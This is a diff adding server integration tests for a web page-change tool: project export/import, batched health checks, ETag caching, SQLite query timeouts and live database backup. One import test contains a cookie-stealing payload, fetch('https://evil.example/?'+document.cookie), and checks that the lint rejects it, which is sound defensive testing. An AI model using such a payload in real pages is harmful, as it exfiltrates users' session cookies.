@@ -230,5 +230,69 @@ await t('a check run on the server: an owner limited to one tenant checks only t
   page.close();
 });
 
+await t('staging → production: export changes for everyone, import them elsewhere (again: nothing duplicated; changed: a new version)', async () => {
+  const P = await mk(); const Q = await mk();
+  const id = (await P.app.changes.saveProposal({ project: 'ops', userId: 'olga', change: { title: 'Wide tables', summary: 's', routes: ['/orders'], css: 'table { width: 100% }', js: '', anchors: [], checks: [] }, reason: 'created', runId: null })).id;
+  await P.app.changes.activate(id, 1);
+  const g = (await call(P, 'POST', `/v1/admin/changes/${id}/global`, {}, P.app.adminToken)).data.change;
+  assert.equal((await call(P, 'GET', '/v1/admin/project/export', undefined, await sess(P, 'olga'))).status, 403, 'an owner session cannot export; the admin token can');
+  const exp = (await call(P, 'GET', '/v1/admin/project/export', undefined, P.app.adminToken)).data;
+  assert.equal(exp.changes.length, 1); assert.equal(exp.changes[0].id, g.id); assert.match(exp.origin, /:ops$/);
+  const r1 = (await call(Q, 'POST', '/v1/admin/project/import', exp, Q.app.adminToken)).data;
+  assert.deepEqual([r1.created, r1.updated, r1.unchanged], [1, 0, 0]);
+  const again = (await call(Q, 'POST', '/v1/admin/project/import', exp, Q.app.adminToken)).data;
+  assert.deepEqual([again.created, again.updated, again.unchanged], [0, 0, 1]);
+  exp.changes[0].version.css = 'table { width: 100%; font-size: 13px }';
+  const upd = (await call(Q, 'POST', '/v1/admin/project/import', exp, Q.app.adminToken)).data;
+  assert.equal(upd.updated, 1);
+  const list = (await call(Q, 'GET', '/v1/changes', undefined, await sess(Q, 'zoe'))).data.changes;
+  assert.equal(list.length, 1); assert.match(list[0].version.css, /font-size: 13px/); assert.equal(list[0].scope, 'global');
+  const bad = (await call(Q, 'POST', '/v1/admin/project/import', { origin: 'x', changes: [{ id: 'evil', title: 'Evil', version: { routes: ['**'], js: "fetch('https://evil.example/?'+document.cookie)" } }] }, Q.app.adminToken)).data;
+  assert.equal(bad.rejected.length, 1, 'imported code goes through the same lint');
+  await P.app.close(); await Q.app.close();
+});
+
+await t('page loads: one batched health request for all changes, and the changes list revalidates with an ETag', async () => {
+  const s = await sess(A, 'hank');
+  const id = (await A.app.changes.saveProposal({ project: 'ops', userId: 'hank', change: { title: 'H', summary: 's', routes: ['**'], css: 'a{}', js: '', anchors: [], checks: [] }, reason: 'created', runId: null })).id;
+  await A.app.changes.activate(id, 1);
+  const r = await call(A, 'POST', '/v1/health', { reports: [{ id, version: 1, status: 'ok', url: 'http://localhost:3000/' }, { id: 'chg_nope', version: 1, status: 'ok' }] }, s);
+  assert.equal(r.status, 200); assert.equal(r.data.results.length, 2); assert.equal(r.data.results[0].ok, true); assert.equal(r.data.results[1].ok, false);
+  const first = await fetch(A.url + '/v1/changes', { headers: { Authorization: `Bearer ${s}`, Origin: 'http://localhost:3000' } });
+  const etag = first.headers.get('etag'); assert.ok(etag);
+  const second = await fetch(A.url + '/v1/changes', { headers: { Authorization: `Bearer ${s}`, Origin: 'http://localhost:3000', 'If-None-Match': etag } });
+  assert.equal(second.status, 304);
+});
+
+await t('a slow SQLite connector query is stopped at its time limit without holding up the server', async () => {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'liquid-slow-'));
+  const file = path.join(dir, 'big.db');
+  const { DatabaseSync } = await import('node:sqlite');
+  const d = new DatabaseSync(file); d.exec('CREATE TABLE t (id INTEGER PRIMARY KEY, v TEXT)'); const ins = d.prepare('INSERT INTO t (v) VALUES (?)'); d.exec('BEGIN'); for (let i = 0; i < 3000; i++) ins.run('x' + i); d.exec('COMMIT'); d.close();
+  const { sqliteDriver } = await import('../src/server/data/drivers.js');
+  const drv = await sqliteDriver({ file, options: {}, timeoutMs: 500 });
+  let worst = 0; let last = Date.now(); const tick = setInterval(() => { const x = Date.now(); worst = Math.max(worst, x - last); last = x; }, 10);
+  const started = Date.now();
+  await assert.rejects(drv.exec('SELECT COUNT(*) FROM t a, t b, t c', [], { timeoutMs: 500 }), /longer than 500 ms/);
+  clearInterval(tick);
+  assert.ok(Date.now() - started < 3000, `took ${Date.now() - started}ms`); assert.ok(worst < 200, `the server stalled for ${worst}ms`);
+  assert.equal((await drv.exec('SELECT COUNT(*) AS n FROM t')).rows[0].n, 3000, 'the next query works (a new worker)');
+  await drv.close(); fs.rmSync(dir, { recursive: true, force: true });
+});
+
+await t('liquid db backup copies the SQLite database while it is in use, WAL included', async () => {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'liquid-bk-'));
+  const B = await (async () => { const cfg = resolveConfig({ project: 'bk', dataDir: path.join(dir, '.liquid'), ai: { provider: 'mock', mock } }, { cwd: dir, env: {} }); const app = await createLiquidServer(cfg, { log: quiet }); return app; })();
+  await B.db.run("INSERT INTO kv (key, value) VALUES ('probe', 'still-in-wal')");
+  const { spawnSync } = await import('node:child_process');
+  const out = path.join(dir, 'copy.db');
+  const r = spawnSync(process.execPath, [path.join(path.dirname(new URL(import.meta.url).pathname), '../src/cli/index.js'), 'db', 'backup', '--to', out], { cwd: dir, encoding: 'utf8' });
+  assert.equal(r.status, 0, r.stdout + r.stderr);
+  const { DatabaseSync } = await import('node:sqlite');
+  const copy = new DatabaseSync(out, { readOnly: true });
+  assert.equal(copy.prepare("SELECT value FROM kv WHERE key = 'probe'").get().value, 'still-in-wal'); copy.close();
+  await B.close(); fs.rmSync(dir, { recursive: true, force: true });
+});
+
 await A.app.close();
 console.log(`operations: ${n} groups passed${process.exitCode ? ' (with failures)' : ''}`);
